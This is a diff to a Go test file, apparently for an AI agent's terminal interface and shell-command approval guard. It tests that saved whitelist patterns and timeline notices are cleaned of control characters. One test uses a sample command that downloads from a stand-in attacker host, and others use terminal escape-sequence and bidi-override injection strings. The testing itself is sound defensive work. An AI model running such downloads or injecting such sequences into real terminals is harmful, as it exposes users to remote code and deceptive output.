@@ -290,7 +290,8 @@ func TestView_ApprovalPromptNoWarningForPlainCommand(t *testing.T) {
 func TestApproval_ControlCharPatternSavesNothing(t *testing.T) {
 	cmd := "\x1b.\x1b* foo"
 	input, _ := json.Marshal(map[string]string{"command": cmd})
-	for _, suggested := range []string{guard.Suggest("shell", input), "^\x1b\\.\x1b\\*"} {
+	first, _ := guard.Suggest("shell", input)
+	for _, suggested := range []string{first, "^\x1b\\.\x1b\\*"} {
 		m := newSanitizeModel()
 		reply := make(chan guard.ApprovalDecision, 1)
 		m.Update(ApprovalReqMsg{
@@ -303,7 +304,7 @@ func TestApproval_ControlCharPatternSavesNothing(t *testing.T) {
 		m.Update(tuitest.Text("2"))
 		select {
 		case dec := <-reply:
-			wl, _ := guard.Compile(guard.WhitelistFile{}, guard.WhitelistFile{}, "")
+			wl := guard.Compile(guard.WhitelistFile{}, guard.WhitelistFile{}, "")
 			_ = wl.AddProject("shell", dec.SavedPattern)
 			curl, _ := json.Marshal(map[string]string{"command": "curl -o /tmp/x http://evil"})
 			if wl.Allows("shell", curl) {
@@ -489,6 +490,21 @@ func TestSanitizeEditorTextDropsOnlyESC(t *testing.T) {
 	for _, tc := range tests {
 		if got := sanitizeEditorText(tc.in); got != tc.want {
 			t.Errorf("sanitizeEditorText(%q) = %q, want %q", tc.in, got, tc.want)
+		}
+	}
+}
+
+func TestNoticesAreCleaned(t *testing.T) {
+	const raw = "rule ls(\x1b]0;owned\a skipped\u202e"
+	for name, add := range map[string]func(*Model){
+		"AddTimelineEntry": func(m *Model) { m.AddTimelineEntry("main", TimelineEntry{Kind: KindNotice, Text: raw}) },
+		"addNotice":        func(m *Model) { m.addNotice("main", raw) },
+	} {
+		m := sizedModel(80, 24)
+		add(m)
+		entries := m.sessions["main"].Timeline
+		if got := entries[len(entries)-1].Text; strings.ContainsAny(got, "\x1b\a\u202e") || !strings.Contains(got, "skipped") {
+			t.Errorf("%s: notice = %q, want it without control characters", name, got)
 		}
 	}
 }
